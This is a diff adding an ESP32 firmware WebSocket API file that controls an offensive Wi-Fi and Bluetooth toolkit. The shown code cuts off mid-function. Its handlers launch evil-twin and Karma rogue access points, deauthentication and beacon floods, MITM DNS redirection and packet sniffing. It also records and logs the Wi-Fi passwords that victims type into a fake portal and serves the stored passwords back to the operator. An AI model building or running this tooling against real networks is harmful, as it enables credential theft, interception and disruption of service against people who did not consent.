@@ -1,0 +1,1025 @@
+#include <string.h>
+#include <esp_timer.h>
+#include <esp_log.h>
+#include <cJSON.h>
+#include <stdarg.h>
+#include "utils.h"
+#include "config.h"
+#include "wifiMng.h"
+#include "evil_twin.h"
+#include "karma_attack.h"
+#include "server_api.h"
+#include "passwordMng.h"
+#include "vendors.h"
+#include "target.h"
+#include "nvs_keys.h"
+#include <stdlib.h>
+#include "mitm.h"
+#include "deauther.h"
+#include "bt_attacks.h"
+
+static const char *TAG = "SERVER_API";
+
+typedef struct {
+    api_command_t cmd;
+    esp_err_t (*handler)(ws_frame_req_t *req);
+} api_cmd_t;
+
+
+const char* mime_from_path(const char* path) {
+    if (strstr(path, ".html")) return "text/html";
+    if (strstr(path, ".css"))  return "text/css";
+    if (strstr(path, ".js"))   return "application/javascript";
+    if (strstr(path, ".png"))  return "image/png";
+    if (strstr(path, ".jpg"))  return "image/jpeg";
+    if (strstr(path, ".ico"))  return "image/x-icon";
+    if (strstr(path, ".svg"))  return "image/svg+xml";
+    return "text/plain";
+}
+
+
+static void shutdown_task(void *pvParameter)
+{
+    vTaskDelay(pdMS_TO_TICKS(1000));
+    evil_twin_stop_attack();
+
+    /* Enter in deep sleep to preserve battery power */
+    /* Only hardware wakeup (Reset button) */
+    //esp_deep_sleep_start();
+
+    vTaskDelete(NULL);
+}
+
+
+static void api_send_status_frame(ws_frame_req_t *req, const char* status, const char *message)
+{
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return;
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "status", status);
+    cJSON_AddStringToObject(root, "message", message);
+
+    char *payload = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (payload == NULL) return;
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = payload;
+    cmd.len = strlen(payload);
+    cmd.need_free = true;
+
+    if (ws_send_command_to_queue(&cmd) != ESP_OK) {
+        free(payload);
+    }
+}
+
+static esp_err_t api_send_custom_json(ws_frame_req_t *req, const char *json) {
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = strdup(json);
+    if (cmd.payload == NULL) return ESP_ERR_NO_MEM;
+    cmd.len = strlen(json);
+    cmd.need_free = true;
+    return ws_send_command_to_queue(&cmd);
+}
+
+
+static esp_err_t api_get_status(ws_frame_req_t *req)
+{
+    /* --- SYSTEM STATS --- */
+    int64_t time_us = esp_timer_get_time();
+    int64_t time_s = time_us / 1000000;
+    int hours = time_s / 3600;
+    int minutes = (time_s % 3600) / 60;
+    int seconds = time_s % 60;
+    char uptime_str[16];
+    snprintf(uptime_str, sizeof(uptime_str), "%02d:%02d:%02d", hours, minutes, seconds);
+
+    size_t total_ram = heap_caps_get_total_size(MALLOC_CAP_DEFAULT);
+    size_t free_ram = heap_caps_get_free_size(MALLOC_CAP_DEFAULT);
+    int ram_usage = (total_ram > 0) ? 100 - ((free_ram * 100) / total_ram) : 0;
+
+    // 1. Target Info
+    target_info_t *et_target = target_get(TARGET_INFO_EVIL_TWIN);
+    if (et_target == NULL) {
+        api_send_status_frame(req, "error", "No evil twin target set");
+        return ESP_FAIL;
+    }
+    target_info_t *et_5g_target = target_get(TARGET_INFO_EVIL_TWIN_5G);
+    
+    int client_count = wifi_sniffer_get_clients_count();
+    int ap_count = wifi_sniffer_get_aps_count();
+    int has_handshake = wifi_sniffer_get_handshake_status_for_target(et_target->bssid);
+
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return ESP_FAIL;
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "type", "get_status");
+    
+    // System
+    cJSON_AddStringToObject(root, "uptime", uptime_str);
+    cJSON_AddNumberToObject(root, "ram", ram_usage);
+    
+    bool is_et_running = (evil_twin_attack_get_status() != EVIL_TWIN_ATTACK_STATUS_IDLE);
+    bool is_deauth_running = deauther_is_running();
+    bool is_karma_running = (karma_attack_get_status() != KARMA_ATTACK_STATUS_IDLE);
+
+    cJSON_AddBoolToObject(root, "et_running", is_et_running);
+    cJSON_AddBoolToObject(root, "deauth_running", is_deauth_running);
+    cJSON_AddBoolToObject(root, "karma_running", is_karma_running);
+    
+    if(is_et_running) {
+        // Basic Target Info
+        cJSON_AddStringToObject(root, "ssid", (char*)et_target->ssid);
+        cJSON_AddNumberToObject(root, "ch", et_target->channel);
+        cJSON_AddNumberToObject(root, "rssi", et_target->rssi);
+        
+        // Advanced Target Info (BSSID, Vendor, Security)
+        char bssid_str[18];
+        snprintf(bssid_str, sizeof(bssid_str), "%02X:%02X:%02X:%02X:%02X:%02X",
+                 et_target->bssid[0], et_target->bssid[1], et_target->bssid[2],
+                 et_target->bssid[3], et_target->bssid[4], et_target->bssid[5]);
+        cJSON_AddStringToObject(root, "bssid", bssid_str);
+        cJSON_AddStringToObject(root, "vendor", vendorToString(et_target->vendor));
+        cJSON_AddStringToObject(root, "auth", authmode_to_str(et_target->authmode));
+
+        // 5GHz Intelligence
+        bool has_5g = (et_5g_target->channel > 0);
+        cJSON_AddBoolToObject(root, "has_5g", has_5g);
+        if(has_5g) {
+            cJSON_AddNumberToObject(root, "ch_5g", et_5g_target->channel);
+            cJSON_AddNumberToObject(root, "rssi_5g", et_5g_target->rssi);
+        }
+    }
+
+    // Sniffer / Environment Stats
+    cJSON_AddNumberToObject(root, "n_clients", client_count);
+    cJSON_AddNumberToObject(root, "n_aps", ap_count);
+    cJSON_AddNumberToObject(root, "hs_state", has_handshake);
+    cJSON_AddNumberToObject(root, "tx_sent", wifi_get_sent_frames());
+    cJSON_AddNumberToObject(root, "tx_drop", wifi_get_dropped_frames());
+
+    char *json_response = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (json_response == NULL) {
+        return ESP_FAIL;
+    }
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = json_response;
+    cmd.len = strlen(json_response);
+    cmd.need_free = true;
+
+    if (ws_send_command_to_queue(&cmd) != ESP_OK) {
+        free(json_response);
+        return ESP_FAIL;
+    }
+    
+    return ESP_OK;
+}
+
+
+static esp_err_t api_admin_get_ap_settings(ws_frame_req_t *req) 
+{
+    char ssid[32] = {0};
+    char password[64] = {0};
+    int32_t channel = 1;
+
+    /* Read value from flash */
+    if( read_string_from_flash(WIFI_SSID_KEY, ssid) != ESP_OK )
+    {
+        strcpy(ssid, DEFAULT_WIFI_SSID);
+    }
+    if( read_string_from_flash(WIFI_PASS_KEY, password) != ESP_OK )
+    {
+        strcpy(password, DEFAULT_WIFI_PASS);
+    }
+    if( read_int_from_flash(WIFI_CHAN_KEY, &channel) != ESP_OK )
+    {
+        channel = DEFAULT_WIFI_CHAN;
+    }
+
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return ESP_FAIL;
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "type", "get_ap_settings");
+    cJSON_AddStringToObject(root, "ssid", ssid);
+    cJSON_AddStringToObject(root, "password", password);
+    cJSON_AddNumberToObject(root, "channel", channel);
+
+    char *json_response = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (!json_response) {
+        return ESP_FAIL;
+    }
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = json_response;
+    cmd.len = strlen(json_response);
+    cmd.need_free = true;
+
+    if (ws_send_command_to_queue(&cmd) != ESP_OK) {
+        free(json_response);
+        return ESP_FAIL;
+    }
+
+    return ESP_OK;
+}
+
+
+static esp_err_t api_admin_set_ap_settings(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    if (!json) {
+        ESP_LOGE(TAG, "Invalid JSON received: %s", req->payload);
+        return ESP_FAIL;
+    }
+    const cJSON *j_ssid = cJSON_GetObjectItemCaseSensitive(json, "ssid");
+    const cJSON *j_password = cJSON_GetObjectItemCaseSensitive(json, "password");
+    const cJSON *j_channel = cJSON_GetObjectItemCaseSensitive(json, "channel");
+
+    char ssid[32] = {0};
+    char password[64] = {0};
+    int channel = 1;
+
+    if (cJSON_IsString(j_ssid)) {
+        strlcpy(ssid, j_ssid->valuestring, sizeof(ssid));
+    }
+    if (cJSON_IsString(j_password)) {
+        strlcpy(password, j_password->valuestring, sizeof(password));
+    }
+    if (cJSON_IsNumber(j_channel)) {
+        channel = j_channel->valueint;
+    }
+    cJSON_Delete(json);
+
+    save_string_to_flash(WIFI_SSID_KEY, (const char *)ssid);
+    save_string_to_flash(WIFI_PASS_KEY, (const char *)password);
+    save_int_to_flash(WIFI_CHAN_KEY, channel);
+
+    api_send_status_frame(req, "ok", "AP settings saved successfully.");
+
+    return ESP_OK;
+}
+
+
+static esp_err_t api_wifi_scan(ws_frame_req_t *req)
+{
+    wifi_scan_config_t scan_config = {
+        .ssid = NULL,
+        .bssid = NULL,
+        .channel = 0,
+        .show_hidden = false,
+        .scan_type = WIFI_SCAN_TYPE_ACTIVE,
+        .scan_time.active.min = 50,
+        .scan_time.active.max = 150
+    };
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.frame_type = WS_TX_FRAME;
+
+    esp_err_t err = esp_wifi_scan_start(&scan_config, true);
+    if (err != ESP_OK) {
+        api_send_status_frame(req, "error", "Failed to start scan");
+        return err;
+    }
+
+    uint16_t ap_count = 0;
+    err = esp_wifi_scan_get_ap_num(&ap_count);
+    if (err != ESP_OK) {
+        api_send_status_frame(req, "error", "Failed to get AP count");
+        return err;
+    }
+
+    wifi_ap_record_t *ap_records = NULL;
+    if (ap_count > 0) {
+        ap_records = (wifi_ap_record_t *)calloc(ap_count, sizeof(wifi_ap_record_t));
+        if (!ap_records) {
+            api_send_status_frame(req, "error", "Out of memory");
+            return ESP_ERR_NO_MEM;
+        }
+
+        err = esp_wifi_scan_get_ap_records(&ap_count, ap_records);
+        if (err != ESP_OK) {
+            free(ap_records);
+            api_send_status_frame(req, "error", "Failed to get AP records");
+            return err;
+        }
+    }
+
+    cJSON *response_obj = cJSON_CreateObject();
+    cJSON_AddNumberToObject(response_obj, "req_id", req->req_id);
+    cJSON_AddStringToObject(response_obj, "type", "scan_result");
+
+    cJSON *root = cJSON_CreateArray();
+    if (!root) {
+        free(ap_records);
+        api_send_status_frame(req, "error", "cJSON_CreateArray failed");
+        return ESP_ERR_NO_MEM;
+    }
+
+    for (int i = 0; i < ap_count; i++) {
+        char ssid[33];
+        memcpy(ssid, ap_records[i].ssid, sizeof(ap_records[i].ssid));
+        ssid[32] = '\0';
+
+        char bssid[18];
+        snprintf(bssid, sizeof(bssid),
+                 "%02X:%02X:%02X:%02X:%02X:%02X",
+                 ap_records[i].bssid[0], ap_records[i].bssid[1], ap_records[i].bssid[2],
+                 ap_records[i].bssid[3], ap_records[i].bssid[4], ap_records[i].bssid[5]);
+
+        cJSON *obj = cJSON_CreateObject();
+        if (!obj) {
+            cJSON_Delete(root);
+            free(ap_records);
+            cJSON_Delete(response_obj);
+            api_send_status_frame(req, "error", "cJSON_CreateObject failed");
+            return ESP_ERR_NO_MEM;
+        }
+
+        cJSON_AddStringToObject(obj, "ssid", ssid);
+        cJSON_AddNumberToObject(obj, "signal", ap_records[i].rssi);
+        cJSON_AddNumberToObject(obj, "channel", ap_records[i].primary);
+        cJSON_AddStringToObject(obj, "bssid", bssid);
+        cJSON_AddStringToObject(obj, "authmode", authmode_to_str(ap_records[i].authmode));
+        cJSON_AddNumberToObject(obj, "authmode_code", ap_records[i].authmode);
+        cJSON_AddNumberToObject(obj, "pairwise_cipher", ap_records[i].pairwise_cipher);
+        cJSON_AddNumberToObject(obj, "group_cipher", ap_records[i].group_cipher);
+        cJSON_AddBoolToObject(obj, "wps", ap_records[i].wps ? 1 : 0);
+        
+        vendors_t vendor = getVendor(ssid, ap_records[i].bssid);
+        cJSON_AddStringToObject(obj, "vendor", vendorToString(vendor));
+        cJSON_AddNumberToObject(obj, "vendor_code", vendor);
+        
+        cJSON_AddItemToArray(root, obj);
+    }
+    cJSON_AddItemToObject(response_obj, "data", root);
+
+    char *json = cJSON_PrintUnformatted(response_obj);
+    if (ap_records) free(ap_records);
+    cJSON_Delete(response_obj);
+
+    if (!json) {
+        return ESP_ERR_NO_MEM;
+    }
+
+    cmd.payload = json; 
+    cmd.len = strlen(json);
+    cmd.need_free = true;
+
+    if(ws_send_command_to_queue(&cmd) != ESP_OK) {
+        free(json);
+        ESP_LOGE(TAG, "Queue full");
+        return ESP_FAIL;
+    }
+
+    return ESP_OK;
+}
+
+
+static esp_err_t api_start_evil_twin(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    if (!json) {
+        api_send_status_frame(req, "error", "Invalid JSON");
+        return ESP_FAIL;
+    }
+
+    target_info_t target_info = { 0 };
+
+    cJSON *j_ssid = cJSON_GetObjectItemCaseSensitive(json, "ssid");
+    cJSON *j_bssid = cJSON_GetObjectItemCaseSensitive(json, "bssid");
+    cJSON *j_chan = cJSON_GetObjectItemCaseSensitive(json, "channel");
+    cJSON *j_rssi = cJSON_GetObjectItemCaseSensitive(json, "signal");
+    cJSON *j_auth = cJSON_GetObjectItemCaseSensitive(json, "authmode_code");
+    cJSON *j_scheme = cJSON_GetObjectItemCaseSensitive(json, "scheme");
+
+    if (cJSON_IsString(j_ssid)) strlcpy((char*)target_info.ssid, j_ssid->valuestring, sizeof(target_info.ssid));
+    if (cJSON_IsNumber(j_chan)) target_info.channel = (uint8_t)j_chan->valueint;
+    if (cJSON_IsNumber(j_rssi)) target_info.rssi = (int8_t)j_rssi->valueint;
+    if (cJSON_IsNumber(j_auth)) target_info.authmode = (wifi_auth_mode_t)j_auth->valueint;
+    if (cJSON_IsNumber(j_scheme)) target_info.attack_scheme = (uint8_t)j_scheme->valueint;
+
+    if (cJSON_IsString(j_bssid)) {
+        sscanf(j_bssid->valuestring, "%hhx:%hhx:%hhx:%hhx:%hhx:%hhx",
+               &target_info.bssid[0], &target_info.bssid[1], &target_info.bssid[2],
+               &target_info.bssid[3], &target_info.bssid[4], &target_info.bssid[5]);
+    }
+
+    cJSON_Delete(json);
+
+    ESP_LOGI(TAG, "Starting Evil Twin on SSID: %s (Ch: %d)", target_info.ssid, target_info.channel);
+    evil_twin_start_attack(&target_info);
+
+    api_send_status_frame(req, "ok", "Evil Twin Started");
+    return ESP_OK;
+}
+
+
+static esp_err_t api_stop_evil_twin(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    if (json) cJSON_Delete(json);
+    
+    evil_twin_stop_attack();
+    api_send_status_frame(req, "ok", "Evil Twin Attack Stopped");
+    return ESP_OK;
+}
+
+
+static esp_err_t api_get_evlitwin_target(ws_frame_req_t *req)
+{
+    target_info_t *target = target_get(TARGET_INFO_EVIL_TWIN);
+    if (target == NULL) {
+        api_send_status_frame(req, "error", "No evil twin target set");
+        return ESP_FAIL;
+    }
+
+    char path[64];
+    strlcpy(path, "/logo/", sizeof(path));
+    strlcat(path, vendorToString(target->vendor), sizeof(path));
+    strlcat(path, ".png", sizeof(path));
+
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return ESP_FAIL;
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "type", "eviltwin_target");
+    cJSON_AddStringToObject(root, "logo", path);
+    cJSON_AddStringToObject(root, "ssid", (const char*)target->ssid);
+    cJSON_AddStringToObject(root, "vendor", vendorToString(target->vendor));
+
+    char *json_response = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (!json_response) return ESP_FAIL;
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = json_response;
+    cmd.len = strlen(json_response);
+    cmd.need_free = true;
+
+    if (ws_send_command_to_queue(&cmd) != ESP_OK) {
+        free(json_response);
+        return ESP_FAIL;
+    }
+    return ESP_OK;
+}
+
+
+static esp_err_t api_check_input_password(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    if (!json) return ESP_FAIL;
+    
+    cJSON *j_pass = cJSON_GetObjectItemCaseSensitive(json, "password");
+    if (!cJSON_IsString(j_pass)) {
+        cJSON_Delete(json);
+        api_send_status_frame(req, "error", "Missing password");
+        return ESP_FAIL;
+    }
+
+    target_info_t *target = target_get(TARGET_INFO_EVIL_TWIN);
+    char buffer[256] = { 0 };
+    snprintf(buffer, sizeof(buffer), "%s,%02X:%02X:%02X:%02X:%02X:%02X,%s", 
+             (const char *)target->ssid, 
+             target->bssid[0], target->bssid[1], target->bssid[2], target->bssid[3], target->bssid[4], target->bssid[5], 
+             j_pass->valuestring);
+    
+    password_manager_save(buffer);
+    ESP_LOGI(TAG, "Captured: %s", buffer);
+
+    bool correct = evil_twin_check_password(j_pass->valuestring);
+    cJSON_Delete(json);
+
+    if (correct) {
+        api_send_status_frame(req, "ok", "Password Correct");
+        ws_log("SUCCESS", "Target %s entered CORRECT password. MITM ACTIVE.", (const char *)target->ssid); 
+    } else {
+        api_send_status_frame(req, "bad", "Password Incorrect");
+        ws_log("WARNING", "Target %s entered WRONG password.", (const char *)target->ssid);
+    }
+    return ESP_OK;
+}
+
+
+static esp_err_t api_get_passwords(ws_frame_req_t *req)
+{
+    FILE *f = fopen(PASSWORD_FILE, "r");
+    char *file_content = NULL;
+    long length = 0;
+
+    if (f) {
+        fseek(f, 0, SEEK_END);
+        length = ftell(f);
+        fseek(f, 0, SEEK_SET);
+        if (length > 0) {
+            file_content = malloc(length + 1);
+            if (file_content) {
+                fread(file_content, 1, length, f);
+                file_content[length] = '\0';
+            }
+        }
+        fclose(f);
+    }
+
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) {
+        if (file_content) free(file_content);
+        return ESP_FAIL;
+    }
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "type", "passwords");
+    cJSON_AddStringToObject(root, "content", file_content ? file_content : "");
+
+    if (file_content) free(file_content);
+
+    char *json_response = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (!json_response) return ESP_FAIL;
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = json_response;
+    cmd.len = strlen(json_response);
+    cmd.need_free = true;
+    ws_send_command_to_queue(&cmd);
+
+    return ESP_OK;
+}
+
+
+static esp_err_t api_karma_scan(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    if (json == NULL) return ESP_FAIL;
+    
+    cJSON *j_act = cJSON_GetObjectItemCaseSensitive(json, "start_stop");
+    if (cJSON_IsNumber(j_act)) {
+        if (j_act->valueint == 1) {
+            karma_attack_probes_scan_start();
+            api_send_status_frame(req, "ok", "Karma Scan Started");
+        } else {
+            karma_attack_probes_scan_stop();
+            api_send_status_frame(req, "ok", "Karma Scan Stopped");
+        }
+    }
+    cJSON_Delete(json);
+    return ESP_OK;
+}
+
+
+static esp_err_t api_get_karma_probes(ws_frame_req_t *req)
+{
+    probe_request_list_t list = {0};
+    if(wifi_sniffer_get_probes(&list) != ESP_OK) return ESP_FAIL;
+    
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return ESP_FAIL;
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "type", "karma_probes");
+    
+    cJSON *arr = cJSON_CreateArray();
+    if (arr == NULL) { cJSON_Delete(root); return ESP_FAIL; }
+    for (int i = 0; i < list.num_probes; i++) {
+        cJSON *item = cJSON_CreateObject();
+        char mac_str[18];
+        snprintf(mac_str, sizeof(mac_str), "%02x:%02x:%02x:%02x:%02x:%02x",
+                    list.probes[i].mac[0], list.probes[i].mac[1], list.probes[i].mac[2],
+                    list.probes[i].mac[3], list.probes[i].mac[4], list.probes[i].mac[5]);
+
+        cJSON_AddStringToObject(item, "mac", mac_str);
+        cJSON_AddStringToObject(item, "ssid", list.probes[i].ssid);
+        cJSON_AddNumberToObject(item, "rssi", list.probes[i].rssi);
+        cJSON_AddNumberToObject(item, "channel", list.probes[i].channel);
+        cJSON_AddItemToArray(arr, item);
+    }
+    cJSON_AddItemToObject(root, "data", arr);
+
+    char *json = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (!json) return ESP_FAIL;
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = json;
+    cmd.len = strlen(json);
+    cmd.need_free = true;
+    ws_send_command_to_queue(&cmd);
+
+    return ESP_OK;
+}
+
+
+static esp_err_t api_karma_set_target(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    if (!json) return ESP_FAIL;
+
+    target_info_t target_info = { 0 };
+    cJSON *j_ssid = cJSON_GetObjectItemCaseSensitive(json, "ssid");
+    cJSON *j_chan = cJSON_GetObjectItemCaseSensitive(json, "channel");
+    cJSON *j_scheme = cJSON_GetObjectItemCaseSensitive(json, "scheme");
+
+    if (cJSON_IsString(j_ssid)) strlcpy((char*)target_info.ssid, j_ssid->valuestring, sizeof(target_info.ssid));
+    if (cJSON_IsNumber(j_chan)) target_info.channel = (uint8_t)j_chan->valueint;
+    if (cJSON_IsNumber(j_scheme)) target_info.attack_scheme = (uint8_t)j_scheme->valueint;
+
+    cJSON_Delete(json);
+
+    karma_attack_set_target(&target_info);
+    api_send_status_frame(req, "ok", "Karma Attack Started");
+    return ESP_OK;
+}
+
+
+static esp_err_t api_deauther_start(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    if (!json) {
+        api_send_status_frame(req, "error", "Invalid JSON");
+        return ESP_FAIL;
+    }
+
+    target_info_t target_info = {0};
+    deauther_attack_type_t attack_type = DEAUTHER_ATTACK_DEAUTH_FRAME;
+    deauther_attack_mode_t attack_mode = DEAUTHER_TARGET_UNICAST;
+    cJSON *j_ssid = cJSON_GetObjectItem(json, "ssid");
+    cJSON *j_bssid = cJSON_GetObjectItem(json, "bssid");
+    cJSON *j_chan = cJSON_GetObjectItem(json, "channel");
+    cJSON *j_mode = cJSON_GetObjectItem(json, "mode");
+    cJSON *j_type = cJSON_GetObjectItem(json, "packet_type");
+
+    if (cJSON_IsString(j_bssid)) {
+        sscanf(j_bssid->valuestring, "%hhx:%hhx:%hhx:%hhx:%hhx:%hhx",
+               &target_info.bssid[0], &target_info.bssid[1], &target_info.bssid[2],
+               &target_info.bssid[3], &target_info.bssid[4], &target_info.bssid[5]);
+    }
+
+    if (cJSON_IsString(j_ssid)) strlcpy((char*)target_info.ssid, j_ssid->valuestring, sizeof(target_info.ssid));
+    if (cJSON_IsNumber(j_chan)) target_info.channel = (uint8_t)j_chan->valueint;
+    if (cJSON_IsNumber(j_type)) attack_type = (deauther_attack_type_t)j_type->valueint;
+
+    if (cJSON_IsString(j_mode) && strcmp(j_mode->valuestring, "broadcast") == 0) {
+        attack_mode = DEAUTHER_TARGET_ALL;
+    } else {
+        attack_mode = DEAUTHER_TARGET_UNICAST;
+    }
+
+    cJSON *j_ssids = cJSON_GetObjectItem(json, "ssids");
+    if (cJSON_IsString(j_ssids)) {
+        deauther_set_flood_ssids(j_ssids->valuestring);
+    }
+
+    cJSON_Delete(json);
+
+    ESP_LOGI(TAG, "Starting Deauth: Type=%d, Broadcast=%d", attack_type, attack_mode);
+    deauther_start(&target_info, attack_type);
+
+    api_send_status_frame(req, "ok", "Deauth Attack Started");
+    return ESP_OK;
+}
+
+
+static esp_err_t api_deauther_stop(ws_frame_req_t *req)
+{
+    deauther_stop();
+    ESP_LOGI(TAG, "Stopping Deauth Attack...");
+    api_send_status_frame(req, "ok", "Deauth Attack Stopped");
+    return ESP_OK;
+}
+
+
+static esp_err_t api_start_raw_sniffer(ws_frame_req_t *req)
+{
+    cJSON *json = cJSON_Parse(req->payload);
+    int channel = 1;
+    bool hopping = false;
+    int type = 0;
+    uint32_t subtype = 0;
+
+    if(json) {
+        // Estrai parametri dal JSON
+        cJSON *j_chan = cJSON_GetObjectItem(json, "channel");
+        cJSON *j_hop = cJSON_GetObjectItem(json, "hopping");
+        cJSON *j_type = cJSON_GetObjectItem(json, "type");
+        cJSON *j_sub = cJSON_GetObjectItem(json, "subtype");
+
+        if(j_chan) channel = j_chan->valueint;
+        if(j_hop) hopping = cJSON_IsTrue(j_hop);
+        if(j_type) type = j_type->valueint;
+        
+        // Usa valuedouble per sicurezza con numeri grandi (0xFFFFFFFF) in JSON
+        if(j_sub) subtype = (uint32_t)j_sub->valueint;
+        
+        cJSON_Delete(json);
+    }
+
+    wifi_sniffer_start_packet_analyzer(true);
+    wifi_start_sniffing();
+
+    // 3. Gestione Canale / Hopping
+    if (hopping) {
+        wifi_sniffer_set_fine_filter(type, subtype, 0);
+        wifi_sniffer_start_channel_hopping(0); 
+    } else {
+        wifi_sniffer_set_fine_filter(type, subtype, channel);
+        wifi_sniffer_start_channel_hopping(channel);
+    }
+    
+    api_send_status_frame(req, "ok", "Sniffer Started");
+    return ESP_OK;
+}
+
+
+static esp_err_t api_stop_raw_sniffer(ws_frame_req_t *req)
+{
+    wifi_stop_sniffing();
+    api_send_status_frame(req, "ok", "Sniffer Stopped");
+    return ESP_OK;
+}
+
+static esp_err_t api_get_mitm_data(ws_frame_req_t *req)
+{
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return ESP_FAIL;
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "status", "ok");
+    
+    // Clients
+    char *buf = malloc(16384);
+    if (buf == NULL) { cJSON_Delete(root); return ESP_FAIL; }
+
+    mitm_get_clients_json(buf, 16384);
+    cJSON *clients_json = cJSON_Parse(buf);
+    if (clients_json) cJSON_AddItemToObject(root, "clients", clients_json);
+    
+    mitm_get_logs_json(buf, 16384);
+    cJSON *logs_json = cJSON_Parse(buf);
+    if (logs_json) cJSON_AddItemToObject(root, "logs", logs_json);
+    free(buf);
+
+    char *json = cJSON_PrintUnformatted(root);
+    cJSON_Delete(root);
+
+    if (json == NULL) return ESP_FAIL;
+
+    ws_frame_req_t cmd;
+    cmd.hd = req->hd;
+    cmd.fd = req->fd;
+    cmd.payload = json;
+    cmd.len = strlen(json);
+    cmd.need_free = true;
+    ws_send_command_to_queue(&cmd);
+    
+    return ESP_OK;
+}
+
+static esp_err_t api_clear_mitm_logs(ws_frame_req_t *req)
+{
+    mitm_clear_logs();
+    api_send_status_frame(req, "ok", "Logs Cleared");
+    return ESP_OK;
+}
+
+static esp_err_t api_set_mitm_config(ws_frame_req_t *req)
+{
+    cJSON *root = cJSON_Parse(req->payload);
+    if (!root) return ESP_FAIL;
+
+    mitm_config_t *cfg = mitm_get_config();
+    cJSON *f = cJSON_GetObjectItem(root, "force");
+    if (cJSON_IsBool(f)) cfg->force_redirect = cJSON_IsTrue(f);
+    
+    cJSON *d = cJSON_GetObjectItem(root, "dns");
+    if (cJSON_IsNumber(d)) cfg->dns_mode = d->valueint;
+
+    cJSON_Delete(root);
+    api_send_status_frame(req, "ok", "MITM Config Updated");
+    return ESP_OK;
+}
+
+static esp_err_t api_start_beacon_flood(ws_frame_req_t *req) {
+    target_info_t fake_target = {0};
+    memset(fake_target.bssid, 0xFF, 6); // Broadcast
+    deauther_start(&fake_target, DEAUTHER_ATTACK_BEACON_FLOOD);
+    api_send_status_frame(req, "ok", "Wifi Flood Started");
+    return ESP_OK;
+}
+
+static esp_err_t api_stop_beacon_flood(ws_frame_req_t *req) {
+    deauther_stop();
+    api_send_status_frame(req, "ok", "Wifi Flood Stopped");
+    return ESP_OK;
+}
+
+static esp_err_t api_bt_scan(ws_frame_req_t *req) {
+    bt_scan_start();
+    api_send_status_frame(req, "ok", "BT Scan Started");
+    return ESP_OK;
+}
+
+static esp_err_t api_bt_scan_results(ws_frame_req_t *req) {
+    bt_scan_result_t *results = bt_get_scan_results();
+    if (results == NULL) {
+        api_send_status_frame(req, "error", "BT not available");
+        return ESP_FAIL;
+    }
+    cJSON *root = cJSON_CreateObject();
+    if (root == NULL) return ESP_FAIL;
+
+    cJSON_AddNumberToObject(root, "req_id", req->req_id);
+    cJSON_AddStringToObject(root, "type", "bt_scan_results");
+    cJSON *arr = cJSON_CreateArray();
+    if (arr == NULL) { cJSON_Delete(root); return ESP_FAIL; }
+    for (int i = 0; i < results->count; i++) {
+        cJSON *item = cJSON_CreateObject();
+        char bda_str[18];
+        snprintf(bda_str, sizeof(bda_str), "%02X:%02X:%02X:%02X:%02X:%02X",
+                 results->devices[i].bda[0], results->devices[i].bda[1], results->devices[i].bda[2],
+                 results->devices[i].bda[3], results->devices[i].bda[4], results->devices[i].bda[5]);
+        cJSON_AddStringToObject(item, "mac", bda_str);
+        cJSON_AddStringToObject(item, "name", results->devices[i].name);
+        cJSON_AddNumberToObject(item, "rssi", results->devices[i].rssi);
+        cJSON_AddBoolToObject(item, "ble", results->devices[i].is_ble);
+        cJSON_AddItemToArray(arr, item);
+    }
+    cJSON_AddItemToObject(root, "devices", arr);
+    char *json = cJSON_PrintUnformatted(root);
+    api_send_custom_json(req, json);
+    free(json);
+    cJSON_Delete(root);
+    return ESP_OK;
+}
+
+static esp_err_t api_bt_attack_start(ws_frame_req_t *req) {
+    cJSON *root = cJSON_Parse(req->payload);
+    if (root == NULL) {
+        api_send_status_frame(req, "error", "Invalid JSON");
+        return ESP_FAIL;
+    }
+    cJSON *type_item = cJSON_GetObjectItem(root, "attack_type");
+    if (type_item == NULL || !cJSON_IsNumber(type_item)) {
